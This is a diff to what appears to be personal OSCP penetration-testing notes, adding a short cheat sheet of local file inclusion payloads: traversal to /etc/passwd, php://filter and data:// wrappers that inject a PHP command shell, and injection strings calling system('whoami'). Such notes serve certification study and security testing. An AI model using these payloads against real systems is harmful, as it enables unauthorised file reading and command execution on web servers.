@@ -143,6 +143,17 @@ ffuf -c -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-50
 
 ### Trying LFI, Xpath, XXE attacks
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2243034120
+```
+#### Common LFI: 
+../../../../../../../../etc/passwd
+php://filter/convert.base64-encode/resource=../../../../../../../../etc/passwd
+php://filter/resource=../../../../../../../../etc/passwd
+data://text/plain,<?php%20echo%20system('ls');?>
+data://text/plain;base64,PD9waHAgZWNobyBzeXN0ZW0oJF9HRVRbImNtZCJdKTs/Pg==&cmd=ls"  
+(Note: The base64 code above is "echo -n '<?php echo system($_GET["cmd"]);?>'")
+'+and+die(show_source('/etc/passwd'))+or+'
+'+and+die(system("whoami"))+or+'
+```
 
 
 ### wordpress scan
